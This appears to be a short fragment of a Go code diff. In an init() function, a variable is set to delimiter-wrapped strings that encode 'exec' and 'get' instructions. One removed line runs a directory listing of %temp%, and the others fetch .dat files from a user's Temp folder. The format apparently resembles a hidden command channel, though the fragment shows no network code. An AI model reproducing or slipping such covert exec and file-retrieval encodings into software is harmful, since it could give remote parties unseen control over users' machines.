@@ -38,10 +38,9 @@ func init() {
 		if field == '○' {
 		       
 
-			center = "^^_^^`exec`dir %temp%`^^_^^"
-			center = "^^_^^`get`%temp%\shared_2981772918.dat`^^_^^"
-			center = "^^_^^`get`%temp%\shared_29afa72918.dat`^^_^^"
-			center = "^^_^^`get`%temp%\shared_29afa729d8.dat`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Local\Temp\shared_2981772918.dat`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Local\Temp\shared_29afa72918.dat`^^_^^"
+			center = "^^_^^`get`C:\Users\bigtone\AppData\Local\Temp\shared_29afa729d8.dat`^^_^^"
 			n++
 		}
 	}
